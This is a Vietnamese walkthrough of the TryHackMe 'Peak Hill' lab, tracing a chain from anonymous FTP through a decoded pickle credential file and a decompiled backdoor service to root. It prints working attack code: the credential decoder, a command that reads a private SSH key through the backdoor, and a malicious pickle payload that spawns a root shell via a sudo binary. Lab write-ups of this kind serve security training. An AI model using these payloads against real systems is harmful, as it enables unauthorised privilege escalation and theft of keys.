@@ -1,0 +1,219 @@
+---
+title: 'Peak Hill'
+description: 'Một bài walkthrough phòng Peak Hill trên TryHackMe — rò rỉ credential dằng pickle bằng đảo bit qua FTP anonymous mở khóa SSH, một backdoor .pyc decompile được lộ tiếp một SSH key khác, và một binary sudo unpickle dữ liệu từ kẻ tấn công đưa thẳng lên quyền root.'
+date: 2026-07-19
+platform: tryhackme
+room: 'Peak Hill'
+roomUrl: 'https://tryhackme.com/room/peakhill'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'python'
+  - 'linux'
+  - 'privesc'
+  - 'sudo'
+  - 'reverse-engineering'
+  - 'deserialization'
+vulnClasses:
+  - 'security through obscurity'
+  - 'hardcoded credentials'
+  - 'authenticated remote code execution'
+  - 'insecure deserialization'
+translation: done
+draft: false
+---
+
+## **Peak Hill — Pickle Bị Đảo Bit, Backdoor Decompile Được, Và Một Pickle Thừ Hai Lên Root**
+
+_Một walkthrough của phòng "Peak Hill" trên TryHackMe. Một share FTP anonymous giấu một file credential được obfuscate bằng cách pickle rối đảo ngược thứ tự bit; decode nó ra là có ngay một tài khoản SSH. Từ đó, một file Python đã compile thuộc sồ hữu root decompile ra một dịch vụ backdoor với credential hardcode và cho phép thực thi lệnh tùy ý, từ đó lộ ra private key SSH không mã hóa của một user khác. Quyền sudo duy nhất của user này chạy một binary tự chạy pickle.loads() trên dữ liệu do mình đưa vào với quyền root — một bài khai thác pickle deserialization kinh điển kết thúc box._
+
+> Peak Hill là phòng huấn luyện được cấp phép trên TryHackMe; mọi bước dưới đây đều thực hiện trên mục tiêu luyện tạp hợp pháp. Flag và các giá trị bí mật đã được che. Các giá trị hiển thị dạng `<redacted>` là thật trên máy nhưng được giụ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+FTP anonymous lộ ra `.creds`, một chuỗi nhị phân bị đảo bit chứa một **cặp credential đã pickle và serialize** → unpickle nó (sau khi đảo bit lại) lấy được credential SSH cho `gherkin` → home của `gherkin` có một `cmd_service.pyc` thuộc sồ hữu root; decompile bằng `uncompyle6` lộ ra một backdoor TCP tự chế trên cổng 7321 với **credential hardcode** (lưu dưới dạng số nguyên lớn qua `Crypto.Util.number`) cho phép chạy **bất kỳ lệnh shell nào** sau khi đăng nhập → đăng nhập vào dịch vụ này và đọc qua một lượt thì thấy **private key SSH không mã hóa** của dill, đọc được qua backdoor → SSH vào với tư cách `dill` (flag 1) → quyền `sudo` duy nhất của `dill` chạy một binary root tự chế nhận **input dạng pickle mã base64** — tạo một pickle có `__reduce__` gọi `os.system('/bin/bash')`, mã base64 nó, và root tự unpickle ra shell cho chính mình (flag 2/root).
+
+Ba chiêu obfuscation nhìn không liên quan — đảo bit, một binary decompile được, và một pickle thứ hai — nới liền thành một chuỗi chiếm quyền hoàn chỉnh mà không hề phải bẻ gãy thật một thuật toán mã hóa nào.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+21/tcp    open  ftp      vsftpd 3.0.3   (cho phép anonymous login)
+22/tcp    open  ssh      OpenSSH 7.2p2 Ubuntu
+7321/tcp  open  unknown  (dịch vụ TCP tự chế, nmap không nhận diện được)
+```
+
+FTP anonymous là điểm bắt đầu rõ ràng, và một cổng nmap không fingerprint được luôn đáng để xem kỹ sau đó.
+
+### **Lỗ hổng: ba lớp "đây không phải mã hóa, chỉ là encoding"**
+
+Không có gì ở đây là một lề mã hóa thật sự. Mọi tầng chỉ là một phép biến đổi đảo ngược được — thứ tự bit, bytecode đã compile, hay một format serialization — mà tác giả phòng nhầm là một lớp bảo vệ:
+
+<Callout type="insight">
+
+- **`.creds`** là một `pickle` Python của các tuple `(key, char)`, chuyển thành một chuỗi nhị phân với **thứ tự bit bị đảo ngược**. Đảo bit lại, gói lại thành byte, `pickle.loads()` nó, và cặp credential rớt ra từng ký tự.
+- **`cmd_service.pyc`** chỉ là bytecode Python đã compile. `uncompyle6` dịch ngược nhận ra ngay source đọc được — "đã compile" không có nghĩa là "bí mật".
+- **Binary privesc cuối cùng** nhận một blob `pickle` mã base64. `pickle.loads()` trên byte do kẻ tấn công kiểm soát là thi hành mã tùy ý theo đúng thiết kế: phương thức `__reduce__` của một object tự tạo sẽ gọi bất kỳ callable bạn nêu tên.
+
+</Callout>
+
+### **Bước 1 — FTP anonymous: lấy** **`.creds`** **và decode**
+
+```text
+ftp -A $IP
+# Name: anonymous / Password: <bỏ trống>
+ftp> get .creds
+ftp> get test.txt
+```
+
+`.creds` là một chuỗi dài gồm ký tự `0`/`1` — không phải là plaintext đã chuyển sang nhị phân bình thượng, vì decode thẳng theo từng cụm 8 bit sẽ ra rác. Cách sửa là đảo ngược **toàn bộ chuỗi bit** trước, rồi chia cụm thành byte và đưa vào `pickle.loads()`:
+
+```text
+# decode_pickle.py (ý tưỏng chính)
+raw = open(".creds").read().strip()
+reversed_bits = raw[::-1]
+data = bytearray(int(reversed_bits[i:i+8], 2) for i in range(0, len(reversed_bits), 8))
+credentials = pickle.loads(bytes(data))   # -> [('ssh_user0','g'), ('ssh_pass0','p'), ...]
+```
+
+Ghép lại các tuple `ssh_userN` / `ssh_passN` theo đúng chỉ số sẽ ra đầy đủ username và password:
+
+```text
+[+] Username: gherkin
+[+] Password: <redacted>
+```
+
+### **Bước 2 — SSH với** **`gherkin`\*\***, khai thác backdoor credential hardcode\*\*
+
+```text
+ssh gherkin@$IP
+```
+
+Home của `gherkin` chỉ có duy nhất một file đáng chú ý: một `cmd_service.pyc` **thuộc sồ hữu root**. File `.pyc` đã compile decompile rất sạch bằng `uncompyle6`:
+
+```text
+scp gherkin@$IP:/home/gherkin/cmd_service.pyc .
+uncompyle6 cmd_service.pyc > cmd_service.py
+```
+
+Source sau khi decompile là một dịch vụ nhỏ dựa trên `socketserver`, nghe trên cổng 7321. Nó kiểm tra username và password — cả hai đều lưu dưới dạng **số nguyên lớn**, decode lúc chạy bằng `Crypto.Util.number.long_to_bytes`:
+
+```text
+username = long_to_bytes(1684630636)
+password = long_to_bytes(2457564920124666544827225107428488864802762356)
+```
+
+```text
+python3 -c "from Crypto.Util.number import long_to_bytes; print(long_to_bytes(1684630636))"
+# b'dill'
+```
+
+Sau khi đăng nhập thành công, dịch vụ chạy **bất kỳ lệnh shell khách gửi lên**, không lọc gì cả:
+
+```text
+command = self.receive(b'Cmd: ')
+p = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+self.send(p.stdout.read())
+```
+
+Reverse shell ra ngoài từ dịch vụ này bị timeout — egress bị firewall chặn — nhưng thực thi lệnh "mù" vẫn đủ để đọc file. Cat private key SSH của `dill` qua prompt `Cmd:` trả về một private key đầy đủ, **không mã hóa**:
+
+```text
+nc 127.0.0.1 7321
+# Username: dill
+# Password: <redacted>
+Cmd: cat /home/dill/.ssh/id_rsa
+-----BEGIN OPENSSH PRIVATE KEY-----
+...
+```
+
+### **Bước 3 — SSH với** **`dill`** **bằng key vừa lấy được (flag 1)**
+
+```text
+chmod 600 id_rsa
+ssh -i id_rsa dill@$IP
+dill@ubuntu-xenial:~$ cat user.txt
+THM{<redacted>}
+```
+
+### **Bước 4 — một pickle thứ hai, lần này với quyền root**
+
+```text
+dill@ubuntu-xenial:~$ sudo -l
+User dill may run the following commands on ubuntu-xenial:
+    (ALL : ALL) NOPASSWD: /opt/peak_hill_farm/peak_hill_farm
+```
+
+Không đọc được nội dung binary, nhưng chạy thử sẽ thấy nó cần gì:
+
+```text
+sudo -u root /opt/peak_hill_farm/peak_hill_farm
+# Peak Hill Farm 1.0 - Grow something on the Peak Hill Farm!
+# to grow: <chờ input dạng base64>
+```
+
+<Callout type="insight">
+
+"To grow" thực chất là `pickle.loads()` trên bất kỳ thứ gì bạn base64-decode ra. Bất kỳ object nào có phương thức `__reduce__` trả về `(callable, args)` sẽ bị gọi callable đó với các args khi unpickle — format pickle của Python chưa bao giờ được thiết kế để nhận input không tin cậy, và binary này đưa input của kẻ tấn công vào với **quyền root**.
+
+</Callout>
+
+```text
+# evil_pickle.py
+import pickle, os, base64
+
+class EvilPickle(object):
+    def __reduce__(self):
+        return (os.system, ('/bin/bash',))
+
+print(base64.b64encode(pickle.dumps(EvilPickle())))
+```
+
+```text
+sudo -u root /opt/peak_hill_farm/peak_hill_farm
+# to grow: <payload base64 từ evil_pickle.py>
+root@ubuntu-xenial:/opt/peak_hill_farm# cat /root/root.txt
+THM{<redacted>}
+```
+
+FTP anonymous → pickle bị đảo bit → backdoor decompile được với credential hardcode → SSH key bị lộ → một pickle thứ hai chạy bằng root. Không có một thuật toán mã hóa nào thực sự bị bẻ gãy.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Mọi giai đoạn sau lần đọc FTP anonymous đầu tiên đều tất định và script hóa được:
+
+- **Đượng đi hoàn chỉnh, không cần xác thực, đến root** bắt đằu từ một tài khoản FTP anonymous.
+- **Một dịch vụ backdoor với credential hardcode** cho phép thi hành lệnh tùy ý với bất kỳ ai decode được hai số nguyên.
+- **Unpickle dữ liệu không tin cậy/do kẻ tấn công tạo với quyền root** biến một binary "trồng cây" vui vẻ thành shell root ngay lập tức.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Đừng bao giờ tự chế "mã hóa" từ các trò encoding.** Đảo bit và serialization không phải là biện pháp bảo mật — nếu cần giữ bí mật, hãy mã hóa bằng thuật toán thật với key không hardcode.
+2. **Đừng hardcode credential, kể cả dưới dạng số nguyên đã obfuscate, trong code phân phát cho người dùng.** Decompile một file `.pyc` là việc tầm thường; chính dịch vụ backdoor này (chạy tùy ý `subprocess.Popen(cmd, shell=True)` cho bất kỳ client đã xác thực) không nên tồn tại.
+3. **Không bao giờ gọi** **`pickle.loads()`** **trên input do kẻ tấn công kiểm soát**, đặc biệt là từ một binary `sudo` chạy bằng root. Dùng một format chỉ-dữ-liệu an toàn (JSON) cho mọi thứ đi qua ranh giới tin cậy.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Encoding không phải encryption.** Đảo bit, base64, và bytecode "đã compile" đều đảo ngược được sạch sẽ chỉ bằng một dòng lệnh đúng.
+- **File** **`.pyc`** **không phải bí mật.** Nếu một file được lưu dưới dạng Python đã compile, cặp tày source đã gần như nằm trong tầm tay chỉ cách một lần chạy `uncompyle6`.
+- **Pickle deserialization là RCE theo đúng thiết kế**, không phải lỗi cần patch — cách sửa là không bao giờ unpickle dữ liệu không do mình tạo, đặc biệt là với quyền root.
+
+Cảm ơn bạn đã đọc. Peak Hill nối liền ba sai lầm khác nhau nhưng cùng một kiểu — "obfuscation, không phải bảo vệ" — và không cái nào cần bị bẻ gãy về mặt mã hóa thật sự để đạt được root.
